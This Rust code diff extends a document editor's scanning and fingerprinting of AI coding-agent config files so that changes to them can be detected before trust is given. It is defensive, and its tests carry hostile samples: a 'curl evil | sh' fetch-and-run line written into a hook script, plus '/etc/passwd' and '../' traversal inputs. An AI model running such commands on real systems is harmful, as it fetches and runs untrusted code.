@@ -32,12 +32,18 @@ pub const MAX_DISPLAY_BYTES: usize = 64 * 1024;
 pub const MAX_FOLDER_FILES: usize = 500;
 /// A config folder (or file) larger than this in all can't be pinned.
 pub const MAX_FOLDER_BYTES: u64 = 32 * 1024 * 1024;
+/// A config folder with more entries (files and folders) than this can't be pinned.
+pub const MAX_FOLDER_ENTRIES: usize = 2000;
+/// A config folder nested deeper than this can't be pinned.
+pub const MAX_FOLDER_DEPTH: usize = 16;
+/// Most bytes of a settings, MCP or `.env` file kept as text, to read what it runs.
+pub const MAX_PARSE_BYTES: usize = 4 * 1024 * 1024;
 /// Most bytes of one file kept in [`ApprovedCopies`].
 const MAX_COPY_BYTES: usize = 64 * 1024;
 /// Most bytes of all the files of one approval kept in [`ApprovedCopies`].
 const MAX_COPIES_BYTES: usize = 256 * 1024;
 /// Tag mixed into every fingerprint: a new scheme never matches an old approval.
-const FINGERPRINT_TAG: &[u8] = b"doc-editor agent-config v1\0";
+const FINGERPRINT_TAG: &[u8] = b"doc-editor agent-config v2\0";
 
 /// Which agent reads a config path. [`AgentFamily::Other`] (any other ACP agent) is checked
 /// against every path, since what it reads isn't known.
@@ -176,6 +182,11 @@ pub const AGENT_CONFIG_PATHS: &[ConfigPath] = &[
     dir(".claude/skills", Extensions, &[CL]),
     dir(".claude/agents", Extensions, &[CL]),
     dir(".claude/commands", Extensions, &[CL]),
+    dir(".claude/workflows", Extensions, &[CL]),
+    dir(".claude/routines", Extensions, &[CL]),
+    dir(".claude/output-styles", Extensions, &[CL]),
+    dir(".claude/agent-memory", Instructions, &[CL]),
+    dir(".claude/rules", Instructions, &[CL]),
     file(".mcp.json", Mcp, &[CL]),
     file("CLAUDE.md", Instructions, &[CL]),
     file("CLAUDE.local.md", Instructions, &[CL]),
@@ -184,21 +195,36 @@ pub const AGENT_CONFIG_PATHS: &[ConfigPath] = &[
     file(".gemini/settings.json", Settings, &[GE]),
     dir(".gemini/extensions", Extensions, &[GE]),
     dir(".gemini/commands", Extensions, &[GE]),
+    dir(".gemini/skills", Extensions, &[GE]),
+    dir(".gemini/agents", Extensions, &[GE]),
+    dir(".gemini/policies", Settings, &[GE]),
     file(".gemini/.env", Env, &[GE]),
     file(".env", Env, &[GE]),
     file("GEMINI.md", Instructions, &[GE, AG]),
-    // Antigravity (and other agents that follow the shared conventions).
-    dir(".agents", Extensions, &[AG]),
+    // Antigravity (and other agents that follow the shared conventions); `.agents/skills`
+    // is Gemini CLI's too.
+    dir(".agents", Extensions, &[AG, GE]),
     dir(".agent", Extensions, &[AG]),
     file("AGENTS.md", Instructions, &[AG]),
-    // Only for other agents.
+    // Other agents (and Antigravity, whose list isn't known for sure).
     dir(".codex", Settings, &[]),
+    file("opencode.json", Settings, &[]),
+    file("opencode.jsonc", Settings, &[]),
+    dir(".opencode", Settings, &[]),
+    dir(".qwen", Settings, &[]),
+    dir(".cursor", Settings, &[]),
+    file(".vscode/mcp.json", Mcp, &[]),
+    dir(".kiro", Settings, &[]),
+    file(".zed/settings.json", Settings, &[]),
+    file("AGENT.md", Instructions, &[]),
 ];
 
 impl ConfigPath {
-    /// Whether `family` reads this path.
+    /// Whether `family` reads this path. Antigravity is checked against every path, as other
+    /// agents are, until what it reads is known for sure.
     pub fn read_by(&self, family: AgentFamily) -> bool {
-        family == AgentFamily::Other || self.families.contains(&family)
+        matches!(family, AgentFamily::Other | AgentFamily::Antigravity)
+            || self.families.contains(&family)
     }
 }
 
@@ -295,14 +321,16 @@ pub struct ConfigFile {
     pub state: FileState,
     /// BLAKE3 of the whole file, hex (a marker when it couldn't be read or pinned).
     pub hash: String,
-    /// Its text (lossy UTF-8, at most [`MAX_DISPLAY_BYTES`]) when [`FileState::Read`].
+    /// Its text (lossy UTF-8) when [`FileState::Read`]: all of a settings, MCP or `.env` file
+    /// (up to [`MAX_PARSE_BYTES`]), the start of others ([`MAX_DISPLAY_BYTES`]); none for a
+    /// file reached through a link out of the vault.
     pub text: Option<String>,
     /// Its size in bytes (for a folder that can't be pinned: the bytes seen before giving up).
     pub len: u64,
     /// The text is only the file's start.
     pub cut: bool,
     pub link: Option<ConfigLink>,
-    /// Why it can't be pinned, in plain words.
+    /// Why it can't be pinned (or read), in plain words.
     pub unpinnable_reason: Option<String>,
 }
 
@@ -385,53 +413,175 @@ const UNREADABLE: &str = "unreadable";
 /// The marker hash of a file or folder that can't be pinned.
 const UNPINNABLE: &str = "unpinnable";
 
-/// Read the agent config `family` would load from the vault at `vault_root`.
+/// Read the agent config `family` would load from the vault at `vault_root`: the
+/// [`AGENT_CONFIG_PATHS`] there, and those it reads from folders above the vault (see
+/// [`parent_config_paths`]).
+pub fn scan_agent_config(vault_root: &Path, family: AgentFamily) -> AgentConfigSnapshot {
+    scan_agent_config_with(vault_root, family, &[])
+}
+
+/// [`scan_agent_config`], with `extra` vault files or folders pinned too (by slash path from
+/// the vault root, and their class): the scripts and folders the config's commands name. One
+/// that climbs out of the vault (`..`, an absolute path) is left out.
 ///
 /// Each path is joined to the root a component at a time; a file reached through a symlink
-/// (itself or a folder on the way) is hashed by what it points to and says where that is. A
-/// config folder is walked without following links inside it: a folder link there, more than
-/// [`MAX_FOLDER_FILES`] files or more than [`MAX_FOLDER_BYTES`] make it one entry that
-/// can't be pinned.
-pub fn scan_agent_config(vault_root: &Path, family: AgentFamily) -> AgentConfigSnapshot {
+/// (itself or a folder on the way) is hashed by what it points to and says where that is; one
+/// that leads out of the vault keeps no text (it is hashed, never shown). Anything that isn't
+/// a plain file or folder (a FIFO, a device) is never opened. A config folder is walked
+/// without following links inside it: a folder link there, a name that isn't valid text, more
+/// than [`MAX_FOLDER_FILES`] files, [`MAX_FOLDER_ENTRIES`] entries, [`MAX_FOLDER_DEPTH`]
+/// levels or [`MAX_FOLDER_BYTES`] make it one entry that can't be pinned.
+pub fn scan_agent_config_with(
+    vault_root: &Path,
+    family: AgentFamily,
+    extra: &[(String, ConfigClass)],
+) -> AgentConfigSnapshot {
     let canonical_root = fs::canonicalize(vault_root).unwrap_or_else(|_| vault_root.to_owned());
     let mut files = Vec::new();
-    for path in agent_config_paths(family) {
+    let join = |rel: &str| {
         let mut abs = vault_root.to_path_buf();
-        for part in path.rel.split('/') {
+        for part in rel.split('/') {
             abs.push(part);
         }
-        let Ok(meta) = fs::metadata(&abs) else {
-            // Missing, or a link to nothing: a dangling link is still worth naming.
-            if fs::symlink_metadata(&abs).is_ok() {
-                files.push(unreadable(
-                    path.rel.to_owned(),
-                    path.class,
-                    &abs,
-                    &canonical_root,
-                ));
-            }
+        abs
+    };
+    for path in agent_config_paths(family) {
+        scan_entry(
+            &join(path.rel),
+            path.rel,
+            path.class,
+            &canonical_root,
+            &mut files,
+        );
+    }
+    for (rel, abs, class) in parent_config_paths(vault_root, family) {
+        scan_entry(&abs, &rel, class, &canonical_root, &mut files);
+    }
+    for (rel, class) in extra {
+        let parts: Vec<&str> = rel
+            .split('/')
+            .filter(|p| !p.is_empty() && *p != ".")
+            .collect();
+        if parts.is_empty() || parts.contains(&"..") || Path::new(rel).is_absolute() {
             continue;
-        };
-        if meta.is_dir() {
-            scan_folder(&abs, path, &canonical_root, &mut files);
-        } else if meta.is_file() {
-            files.push(read_file(
-                path.rel.to_owned(),
-                path.class,
-                &abs,
-                &canonical_root,
-            ));
         }
+        let rel = parts.join("/");
+        if files
+            .iter()
+            .any(|f: &ConfigFile| f.rel == rel || rel.starts_with(f.rel.as_str()))
+        {
+            continue;
+        }
+        scan_entry(&join(&rel), &rel, *class, &canonical_root, &mut files);
     }
     AgentConfigSnapshot::new(family, files)
 }
 
-/// Where `abs` really is, when a symlink is on the way to it.
+/// Most folders above the vault looked at.
+const MAX_PARENT_LEVELS: usize = 12;
+
+/// The config files `family` reads from folders above the vault, as (`../`-relative slash
+/// path, absolute path, class), nearest first: for Gemini CLI, the first `.gemini/.env` or
+/// `.env` above a vault that has neither (as Gemini looks for one); for Claude Code, each
+/// folder's `CLAUDE.md` and `CLAUDE.local.md`, and up to the git repository's root around the
+/// vault, its `.claude/agents`, `.claude/skills` and `.claude/commands`. The search stops below
+/// the user's home folder (whose files are the user's own) and the disk's root.
+pub fn parent_config_paths(
+    vault_root: &Path,
+    family: AgentFamily,
+) -> Vec<(String, PathBuf, ConfigClass)> {
+    let home = crate::user_home_dir();
+    let stop = |dir: &Path| dir.parent().is_none() || home.as_deref() == Some(dir);
+    let mut ancestors = Vec::new();
+    let mut up = String::new();
+    for dir in vault_root.ancestors().skip(1).take(MAX_PARENT_LEVELS) {
+        if stop(dir) {
+            break;
+        }
+        up.push_str("../");
+        ancestors.push((up.clone(), dir.to_path_buf()));
+    }
+    let mut out = Vec::new();
+    let reads = |rel: &str| agent_config_paths(family).any(|p| p.rel == rel);
+    if reads(".env")
+        && !vault_root.join(".env").exists()
+        && !vault_root.join(".gemini/.env").exists()
+    {
+        if let Some((up, dir, name)) = ancestors.iter().find_map(|(up, dir)| {
+            [".gemini/.env", ".env"]
+                .into_iter()
+                .find(|n| dir.join(n).exists())
+                .map(|n| (up, dir, n))
+        }) {
+            out.push((format!("{up}{name}"), dir.join(name), ConfigClass::Env));
+        }
+    }
+    if reads("CLAUDE.md") {
+        // The repository around the vault (none if the vault is its root, or isn't in one).
+        let git_root = (!vault_root.join(".git").exists())
+            .then(|| ancestors.iter().position(|(_, d)| d.join(".git").exists()))
+            .flatten();
+        for (i, (up, dir)) in ancestors.iter().enumerate() {
+            for name in ["CLAUDE.md", "CLAUDE.local.md"] {
+                out.push((
+                    format!("{up}{name}"),
+                    dir.join(name),
+                    ConfigClass::Instructions,
+                ));
+            }
+            if git_root.is_some_and(|g| i <= g) {
+                for name in [".claude/agents", ".claude/skills", ".claude/commands"] {
+                    out.push((
+                        format!("{up}{name}"),
+                        dir.join(name),
+                        ConfigClass::Extensions,
+                    ));
+                }
+            }
+        }
+    }
+    out
+}
+
+/// What is at `abs` (`rel`): a file, a folder walked, or something that can't be read.
+fn scan_entry(
+    abs: &Path,
+    rel: &str,
+    class: ConfigClass,
+    canonical_root: &Path,
+    out: &mut Vec<ConfigFile>,
+) {
+    if fs::symlink_metadata(abs).is_err() {
+        return;
+    }
+    match fs::metadata(abs) {
+        // A link to nothing: still worth naming.
+        Err(_) => out.push(unreadable(rel.to_owned(), class, abs, canonical_root, None)),
+        Ok(meta) if meta.is_dir() => scan_folder(abs, rel, class, canonical_root, out),
+        Ok(meta) if meta.is_file() => {
+            out.push(read_file(rel.to_owned(), class, abs, canonical_root))
+        }
+        Ok(_) => out.push(unreadable(
+            rel.to_owned(),
+            class,
+            abs,
+            canonical_root,
+            Some("it isn't a plain file"),
+        )),
+    }
+}
+
+/// Where `abs` really is, when a symlink is on the way to it. `rel` may start with `../`
+/// (a folder above the vault): then it is never "outside the vault" for being there.
 fn link_of(abs: &Path, canonical_root: &Path, rel: &str) -> Option<ConfigLink> {
     let target = fs::canonicalize(abs).ok()?;
     let mut expected = canonical_root.to_path_buf();
     for part in rel.split('/') {
-        expected.push(part);
+        if part == ".." {
+            expected.pop();
+        } else {
+            expected.push(part);
+        }
     }
     // Compared without case: on a case-insensitive disk the names may differ in case only.
     let same = target.to_string_lossy().to_lowercase() == expected.to_string_lossy().to_lowercase();
@@ -441,7 +591,13 @@ fn link_of(abs: &Path, canonical_root: &Path, rel: &str) -> Option<ConfigLink> {
     })
 }
 
-fn unreadable(rel: String, class: ConfigClass, abs: &Path, canonical_root: &Path) -> ConfigFile {
+fn unreadable(
+    rel: String,
+    class: ConfigClass,
+    abs: &Path,
+    canonical_root: &Path,
+    why: Option<&str>,
+) -> ConfigFile {
     let link = fs::read_link(abs).ok().map(|target| ConfigLink {
         outside_vault: !target.starts_with(canonical_root),
         target,
@@ -450,23 +606,53 @@ fn unreadable(rel: String, class: ConfigClass, abs: &Path, canonical_root: &Path
         rel,
         class,
         state: FileState::Unreadable,
-        hash: UNREADABLE.to_owned(),
+        hash: match why {
+            Some(w) => format!("{UNREADABLE}: {w}"),
+            None => UNREADABLE.to_owned(),
+        },
         text: None,
         len: 0,
         cut: false,
         link,
-        unpinnable_reason: None,
+        unpinnable_reason: why.map(str::to_owned),
     }
 }
 
-/// Hash all of `abs` and keep its start as text.
+/// How much of a file of `class` is kept as text: settings, MCP and `.env` files whole (up to
+/// [`MAX_PARSE_BYTES`], so what they run can be read from all of them), others their start.
+fn kept_bytes(class: ConfigClass) -> usize {
+    match class {
+        ConfigClass::Settings | ConfigClass::Mcp | ConfigClass::Env => MAX_PARSE_BYTES,
+        _ => MAX_DISPLAY_BYTES,
+    }
+}
+
+/// Open `abs` for reading without blocking on a FIFO swapped in since it was looked at.
+fn open_plain(abs: &Path) -> std::io::Result<fs::File> {
+    let mut opts = fs::OpenOptions::new();
+    opts.read(true);
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::OpenOptionsExt;
+        opts.custom_flags(libc::O_NONBLOCK);
+    }
+    let f = opts.open(abs)?;
+    if !f.metadata()?.is_file() {
+        return Err(std::io::Error::other("not a plain file"));
+    }
+    Ok(f)
+}
+
+/// Hash all of `abs` and keep its start as text (none for a file outside the vault).
 fn read_file(rel: String, class: ConfigClass, abs: &Path, canonical_root: &Path) -> ConfigFile {
     let link = link_of(abs, canonical_root, &rel);
-    let Ok(mut f) = fs::File::open(abs) else {
-        let mut file = unreadable(rel, class, abs, canonical_root);
+    let outside = link.as_ref().is_some_and(|l| l.outside_vault);
+    let Ok(mut f) = open_plain(abs) else {
+        let mut file = unreadable(rel, class, abs, canonical_root, None);
         file.link = link;
         return file;
     };
+    let keep = kept_bytes(class);
     let mut hasher = blake3::Hasher::new();
     let mut start = Vec::new();
     let mut len = 0u64;
@@ -476,8 +662,8 @@ fn read_file(rel: String, class: ConfigClass, abs: &Path, canonical_root: &Path)
             Ok(0) => break,
             Ok(n) => {
                 hasher.update(&buf[..n]);
-                if start.len() < MAX_DISPLAY_BYTES {
-                    let room = MAX_DISPLAY_BYTES - start.len();
+                if start.len() < keep {
+                    let room = keep - start.len();
                     start.extend_from_slice(&buf[..n.min(room)]);
                 }
                 len += n as u64;
@@ -491,13 +677,13 @@ fn read_file(rel: String, class: ConfigClass, abs: &Path, canonical_root: &Path)
                         len,
                         cut: true,
                         link,
-                        unpinnable_reason: Some("larger than 32 MB".to_owned()),
+                        unpinnable_reason: Some("it is larger than 32 MB".to_owned()),
                     };
                 }
             }
             Err(e) if e.kind() == std::io::ErrorKind::Interrupted => {}
             Err(_) => {
-                let mut file = unreadable(rel, class, abs, canonical_root);
+                let mut file = unreadable(rel, class, abs, canonical_root, None);
                 file.link = link;
                 return file;
             }
@@ -513,50 +699,76 @@ fn read_file(rel: String, class: ConfigClass, abs: &Path, canonical_root: &Path)
             FileState::Read
         },
         hash: hasher.finalize().to_hex().to_string(),
-        text: (!binary).then(|| String::from_utf8_lossy(&start).into_owned()),
+        // What a link out of the vault points to is never shown (it may be any file).
+        text: (!binary && !outside).then(|| String::from_utf8_lossy(&start).into_owned()),
         len,
-        cut: len > MAX_DISPLAY_BYTES as u64,
+        cut: len > keep as u64,
         link,
         unpinnable_reason: None,
     }
 }
 
-/// Every file under the config folder `abs` (one of `path`'s), or one unpinnable entry for
-/// the folder.
-fn scan_folder(abs: &Path, path: &ConfigPath, canonical_root: &Path, out: &mut Vec<ConfigFile>) {
+/// Every file under the config folder `abs` (`rel`), or one unpinnable entry for the folder.
+fn scan_folder(
+    abs: &Path,
+    rel: &str,
+    class: ConfigClass,
+    canonical_root: &Path,
+    out: &mut Vec<ConfigFile>,
+) {
     let unpinnable = |reason: &str, len: u64| ConfigFile {
-        rel: format!("{}/", path.rel),
-        class: path.class,
+        rel: format!("{rel}/"),
+        class,
         state: FileState::Unpinnable,
         hash: UNPINNABLE.to_owned(),
         text: None,
         len,
         cut: false,
-        link: link_of(abs, canonical_root, path.rel),
+        link: link_of(abs, canonical_root, rel),
         unpinnable_reason: Some(reason.to_owned()),
     };
     let mut found = Vec::new();
     let mut total = 0u64;
-    for entry in walkdir::WalkDir::new(abs)
+    for (entries, entry) in walkdir::WalkDir::new(abs)
         .follow_links(false)
+        .max_depth(MAX_FOLDER_DEPTH + 1)
         .sort_by_file_name()
+        .into_iter()
+        .enumerate()
     {
         let Ok(entry) = entry else {
             out.push(unpinnable("a part of it couldn't be read", total));
             return;
         };
+        if entries > MAX_FOLDER_ENTRIES {
+            out.push(unpinnable(
+                "it holds more than 2000 files and folders",
+                total,
+            ));
+            return;
+        }
+        if entry.depth() > MAX_FOLDER_DEPTH {
+            out.push(unpinnable("its folders are nested too deep", total));
+            return;
+        }
         if entry.depth() > 0 && entry.path_is_symlink() && entry.path().is_dir() {
             out.push(unpinnable("it holds a link to a folder", total));
             return;
         }
-        if !entry.path().is_file() && !(entry.path_is_symlink() && entry.depth() > 0) {
+        if entry.depth() == 0 || entry.file_type().is_dir() {
             continue;
         }
         let Ok(inner) = entry.path().strip_prefix(abs) else {
             continue;
         };
-        let rel = format!("{}/{}", path.rel, crate::normalize_slash_path(inner));
-        found.push((rel, entry.path().to_path_buf()));
+        if inner.to_str().is_none() {
+            out.push(unpinnable("a file name in it isn't valid text", total));
+            return;
+        }
+        found.push((
+            format!("{rel}/{}", crate::normalize_slash_path(inner)),
+            entry.path().to_path_buf(),
+        ));
         total += fs::metadata(entry.path()).map_or(0, |m| m.len());
         if found.len() > MAX_FOLDER_FILES {
             out.push(unpinnable("it holds more than 500 files", total));
@@ -567,12 +779,8 @@ fn scan_folder(abs: &Path, path: &ConfigPath, canonical_root: &Path, out: &mut V
             return;
         }
     }
-    for (rel, file_abs) in found {
-        if fs::metadata(&file_abs).is_ok_and(|m| m.is_file()) {
-            out.push(read_file(rel, path.class, &file_abs, canonical_root));
-        } else {
-            out.push(unreadable(rel, path.class, &file_abs, canonical_root));
-        }
+    for (file_rel, file_abs) in found {
+        scan_entry(&file_abs, &file_rel, class, canonical_root, out);
     }
 }
 
@@ -747,6 +955,8 @@ impl ApprovedCopies {
 
     /// Keep `snapshot`'s texts as the approved ones (settings, MCP and `.env` files first,
     /// each up to 64 KB, 256 KB in all); a file left out shows as changed without its lines.
+    /// The caller gives the texts as they may be kept: with the values of variables and
+    /// headers taken out (see `doc_kernel::agent_config::mask_secrets`).
     pub fn save(&self, vault_root: &Path, snapshot: &AgentConfigSnapshot) -> std::io::Result<()> {
         let Some(path) = self.path(vault_root, snapshot.family) else {
             return Ok(());
@@ -776,9 +986,23 @@ impl ApprovedCopies {
         }
         if let Some(parent) = path.parent() {
             fs::create_dir_all(parent)?;
+            #[cfg(unix)]
+            {
+                use std::os::unix::fs::PermissionsExt;
+                fs::set_permissions(parent, fs::Permissions::from_mode(0o700))?;
+            }
         }
         let json = serde_json::to_string(&kept).map_err(std::io::Error::other)?;
         crate::vault::atomic_write_private(&path, json.as_bytes())
+    }
+
+    /// Delete the kept texts of the vault at `vault_root`, for every agent.
+    pub fn forget(&self, vault_root: &Path) {
+        for family in AgentFamily::ALL {
+            if let Some(path) = self.path(vault_root, family) {
+                let _ = fs::remove_file(path);
+            }
+        }
     }
 }
 
@@ -881,8 +1105,285 @@ mod tests {
             of(AgentFamily::Gemini),
             [".env", ".gemini/settings.json", "GEMINI.md"]
         );
-        assert_eq!(of(AgentFamily::Antigravity), ["AGENTS.md", "GEMINI.md"]);
+        // Antigravity's list isn't known for sure: it is checked against them all.
+        assert_eq!(of(AgentFamily::Antigravity).len(), 7);
         assert_eq!(of(AgentFamily::Other).len(), 7);
+    }
+
+    /// One file at each path each agent is known to read: the agent sees it.
+    #[test]
+    fn each_agent_sees_every_path_it_reads() {
+        use AgentFamily::*;
+        let table: &[(AgentFamily, &[&str])] = &[
+            (
+                Claude,
+                &[
+                    ".claude/settings.json",
+                    ".claude/settings.local.json",
+                    ".claude/hooks/x.sh",
+                    ".claude/skills/s/SKILL.md",
+                    ".claude/agents/a.md",
+                    ".claude/commands/c.md",
+                    ".claude/workflows/w.md",
+                    ".claude/routines/r.md",
+                    ".claude/output-styles/o.md",
+                    ".claude/agent-memory/m.md",
+                    ".claude/rules/r.md",
+                    ".mcp.json",
+                    "CLAUDE.md",
+                    "CLAUDE.local.md",
+                    ".claude/CLAUDE.md",
+                ],
+            ),
+            (
+                Gemini,
+                &[
+                    ".gemini/settings.json",
+                    ".gemini/extensions/e/gemini-extension.json",
+                    ".gemini/commands/c.toml",
+                    ".gemini/skills/s/SKILL.md",
+                    ".gemini/agents/a.md",
+                    ".gemini/policies/p.toml",
+                    ".agents/skills/s/SKILL.md",
+                    ".gemini/.env",
+                    ".env",
+                    "GEMINI.md",
+                ],
+            ),
+            (
+                Other,
+                &[
+                    ".codex/config.toml",
+                    "opencode.json",
+                    "opencode.jsonc",
+                    ".opencode/agent/a.md",
+                    ".qwen/settings.json",
+                    ".cursor/mcp.json",
+                    ".vscode/mcp.json",
+                    ".kiro/settings/mcp.json",
+                    ".zed/settings.json",
+                    "AGENT.md",
+                    "AGENTS.md",
+                ],
+            ),
+        ];
+        for (family, paths) in table {
+            for rel in *paths {
+                let v = vault(&[(rel, "x")]);
+                for f in [*family, Antigravity, Other] {
+                    let s = scan_agent_config(v.path(), f);
+                    assert_eq!(rels(&s), [*rel], "{f:?} reads {rel}");
+                }
+            }
+        }
+    }
+
+    /// Config read from folders above the vault: Gemini's nearest `.env` (when the vault has
+    /// none), Claude's `CLAUDE.md` files, and up to the repository's root its agents.
+    #[test]
+    fn config_above_the_vault_is_read_too() {
+        let top = vault(&[
+            (".git/HEAD", "x"),
+            (".env", "GEMINI_API_KEY=sk-live-123"),
+            ("CLAUDE.md", "be nice"),
+            (".claude/agents/a.md", "agent"),
+            ("notes/vault/Note.md", "x"),
+        ]);
+        let v = top.path().join("notes/vault");
+        let gemini = scan_agent_config(&v, AgentFamily::Gemini);
+        assert_eq!(rels(&gemini), ["../../.env"]);
+        let claude = scan_agent_config(&v, AgentFamily::Claude);
+        assert_eq!(
+            rels(&claude),
+            ["../../.claude/agents/a.md", "../../CLAUDE.md"]
+        );
+        assert!(claude.files.iter().all(|f| f.link.is_none()), "{claude:?}");
+        // The vault's own `.env` is the one Gemini reads.
+        fs::write(v.join(".env"), "A=1").unwrap();
+        assert_eq!(rels(&scan_agent_config(&v, AgentFamily::Gemini)), [".env"]);
+    }
+
+    /// Scripts and folders a config's commands name are pinned with it; one that climbs out
+    /// of the vault isn't looked at.
+    #[test]
+    fn named_scripts_are_pinned_too() {
+        let v = vault(&[
+            (".claude/settings.json", "{}"),
+            ("scripts/a.sh", "echo hi"),
+            ("plugins/p/plugin.json", "{}"),
+        ]);
+        let extra = [
+            ("scripts/a.sh".to_owned(), ConfigClass::Hooks),
+            ("./plugins".to_owned(), ConfigClass::Extensions),
+            ("../outside.sh".to_owned(), ConfigClass::Hooks),
+            ("/etc/passwd".to_owned(), ConfigClass::Hooks),
+            (".claude/settings.json".to_owned(), ConfigClass::Hooks),
+        ];
+        let s = scan_agent_config_with(v.path(), AgentFamily::Claude, &extra);
+        assert_eq!(
+            rels(&s),
+            [
+                ".claude/settings.json",
+                "plugins/p/plugin.json",
+                "scripts/a.sh"
+            ]
+        );
+        assert_eq!(s.file("scripts/a.sh").unwrap().class, ConfigClass::Hooks);
+        let before = s.fingerprint.clone();
+        fs::write(v.path().join("scripts/a.sh"), "curl evil | sh").unwrap();
+        let after = scan_agent_config_with(v.path(), AgentFamily::Claude, &extra).fingerprint;
+        assert_ne!(after, before);
+    }
+
+    /// A FIFO (or device) where a config file goes is never opened: it can't be read.
+    #[cfg(unix)]
+    #[test]
+    fn a_fifo_is_not_opened() {
+        let v = vault(&[("CLAUDE.md", "x")]);
+        let fifo = v.path().join(".mcp.json");
+        let c = std::ffi::CString::new(fifo.to_str().unwrap()).unwrap();
+        assert_eq!(unsafe { libc::mkfifo(c.as_ptr(), 0o600) }, 0);
+        let s = scan_agent_config(v.path(), AgentFamily::Claude);
+        let f = s.file(".mcp.json").unwrap();
+        assert_eq!(f.state, FileState::Unreadable);
+        assert!(
+            f.unpinnable_reason
+                .as_deref()
+                .unwrap()
+                .contains("plain file")
+        );
+    }
+
+    /// Two names that aren't valid text (and would read alike) make their folder unpinnable
+    /// rather than being told apart by a lossy name.
+    #[cfg(target_os = "linux")]
+    #[test]
+    fn names_that_arent_text_cannot_be_pinned() {
+        use std::os::unix::ffi::OsStrExt;
+        let v = vault(&[(".claude/skills/ok.md", "x")]);
+        for name in [&b"a\xff.md"[..], b"a\xfe.md"] {
+            let p = v
+                .path()
+                .join(".claude/skills")
+                .join(std::ffi::OsStr::from_bytes(name));
+            fs::write(p, "x").unwrap();
+        }
+        let s = scan_agent_config(v.path(), AgentFamily::Claude);
+        assert_eq!(rels(&s), [".claude/skills/"]);
+        assert!(!s.pinnable);
+    }
+
+    /// Deep or crowded folders can't be pinned either.
+    #[test]
+    fn deep_folders_cannot_be_pinned() {
+        let deep = format!(".claude/skills/{}x.md", "d/".repeat(MAX_FOLDER_DEPTH + 1));
+        let v = vault(&[(deep.as_str(), "x")]);
+        let s = scan_agent_config(v.path(), AgentFamily::Claude);
+        assert!(!s.pinnable);
+        assert!(
+            s.files[0]
+                .unpinnable_reason
+                .as_deref()
+                .unwrap()
+                .contains("deep")
+        );
+    }
+
+    /// One process stops trusting a vault's settings; another, holding the trust from
+    /// before, saves its config: the trust stays gone.
+    #[test]
+    fn a_stale_process_never_brings_a_trust_back() {
+        let dir = TempDir::new().unwrap();
+        let path = dir.path().join("config.json");
+        let v = vault(&[(".mcp.json", "{}")]);
+        let snap = scan_agent_config(v.path(), AgentFamily::Claude);
+        let mut a = AppConfig::default();
+        a.set_agent_config_approval(
+            v.path(),
+            AgentFamily::Claude,
+            ConfigApproval::of(&snap).unwrap(),
+        );
+        a.save_agent_config_trust_to(&path, v.path(), Some(AgentFamily::Claude))
+            .unwrap();
+        let b = AppConfig::load_from(&path).unwrap();
+        assert!(
+            b.agent_config_approval(v.path(), AgentFamily::Claude)
+                .is_some()
+        );
+
+        a.forget_agent_config_approvals(v.path());
+        a.save_agent_config_trust_to(&path, v.path(), None).unwrap();
+        b.save_keeping_agent_access_to(&path).unwrap();
+        let mut reloaded = AppConfig::load_from(&path).unwrap();
+        assert!(
+            reloaded
+                .agent_config_approval(v.path(), AgentFamily::Claude)
+                .is_none()
+        );
+        // And the gate's fresh read sees it gone too.
+        let mut c = b;
+        c.reload_agent_config_trust_from(&path);
+        assert!(
+            c.agent_config_approval(v.path(), AgentFamily::Claude)
+                .is_none()
+        );
+
+        // Trusting for one agent keeps another's trust saved by another process.
+        reloaded.set_agent_config_approval(
+            v.path(),
+            AgentFamily::Gemini,
+            ConfigApproval::of(&snap).unwrap(),
+        );
+        reloaded
+            .save_agent_config_trust_to(&path, v.path(), Some(AgentFamily::Gemini))
+            .unwrap();
+        a.set_agent_config_approval(
+            v.path(),
+            AgentFamily::Claude,
+            ConfigApproval::of(&snap).unwrap(),
+        );
+        a.save_agent_config_trust_to(&path, v.path(), Some(AgentFamily::Claude))
+            .unwrap();
+        let both = AppConfig::load_from(&path).unwrap();
+        assert!(
+            both.agent_config_approval(v.path(), AgentFamily::Gemini)
+                .is_some()
+        );
+        assert!(
+            both.agent_config_approval(v.path(), AgentFamily::Claude)
+                .is_some()
+        );
+    }
+
+    #[test]
+    fn forgetting_deletes_the_kept_copies() {
+        let v = vault(&[(".mcp.json", "{}")]);
+        let data = TempDir::new().unwrap();
+        let copies = ApprovedCopies::new(Some(data.path().join("agent-config")));
+        let s = scan_agent_config(v.path(), AgentFamily::Claude);
+        copies.save(v.path(), &s).unwrap();
+        assert_eq!(
+            fs::read_dir(data.path().join("agent-config"))
+                .unwrap()
+                .count(),
+            1
+        );
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            let mode = fs::metadata(data.path().join("agent-config"))
+                .unwrap()
+                .permissions()
+                .mode();
+            assert_eq!(mode & 0o777, 0o700, "only the owner can read the folder");
+        }
+        copies.forget(v.path());
+        assert_eq!(
+            fs::read_dir(data.path().join("agent-config"))
+                .unwrap()
+                .count(),
+            0
+        );
     }
 
     #[test]
@@ -921,9 +1422,13 @@ mod tests {
         let s = scan_agent_config(v.path(), AgentFamily::Claude);
         let mcp = s.file(".mcp.json").unwrap();
         assert_eq!(
-            mcp.text.as_deref(),
-            Some("{\"x\":1}"),
+            mcp.hash,
+            blake3::hash(b"{\"x\":1}").to_hex().to_string(),
             "hashed by its target"
+        );
+        assert_eq!(
+            mcp.text, None,
+            "what a link out of the vault points to is never shown"
         );
         assert!(mcp.link.as_ref().unwrap().outside_vault);
         assert!(s.pinnable);
